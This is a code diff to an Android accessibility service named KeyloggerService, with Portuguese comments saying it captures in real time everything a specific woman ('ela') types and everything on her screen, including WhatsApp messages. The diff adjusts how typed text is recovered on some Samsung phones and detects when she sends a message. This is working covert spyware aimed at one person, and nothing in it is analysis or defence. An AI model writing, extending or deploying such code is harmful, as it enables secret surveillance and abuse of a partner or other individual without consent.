@@ -9,10 +9,7 @@ import android.view.accessibility.AccessibilityEvent
  * Captura em TEMPO REAL:
  * 1. tudo que ELA digita (eventos de texto do teclado);
  * 2. tudo que APARECE NA TELA dela — inclusive mensagens recebidas com o chat
- *    aberto, quando o WhatsApp suprime a notificação. Quando uma mensagem nova
- *    entra na conversa, a lista rola sozinha e dispara TYPE_WINDOW_CONTENT_CHANGED:
- *    lemos as bolhas visíveis e enviamos só as que são novas (com throttle de 1,5s
- *    por app para não sobrecarregar).
+ *    aberto, quando o WhatsApp suprime a notificação.
  */
 class KeyloggerService : AccessibilityService() {
 
@@ -44,13 +41,11 @@ class KeyloggerService : AccessibilityService() {
         when (event.eventType) {
             AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
                 // Em alguns aparelhos (Samsung/One UI) o event.text vem VAZIO;
-                // nesse caso lemos o texto do nó focado — senão a digitação some.
+                // nesse caso lemos o texto do nó de origem do evento.
                 var full = event.text.joinToString("") { it.toString() }
                 if (full.isEmpty()) {
-                    full = try { event.source?.text?.toString().orEmpty() } catch (_: Exception) { "" }
-                }
-                if (full.isEmpty()) {
-                    full = try { rootInActiveWindow?.findFocus()?.text?.toString().orEmpty() } catch (_: Exception) { "" }
+                    val src = try { event.source } catch (_: Exception) { null }
+                    full = try { src?.text?.toString().orEmpty() } catch (_: Exception) { "" }
                 }
                 val last = lastTextByPackage[pkg] ?: ""
                 // Campo esvaziou => ela APERTOU ENVIAR: manda o que estava
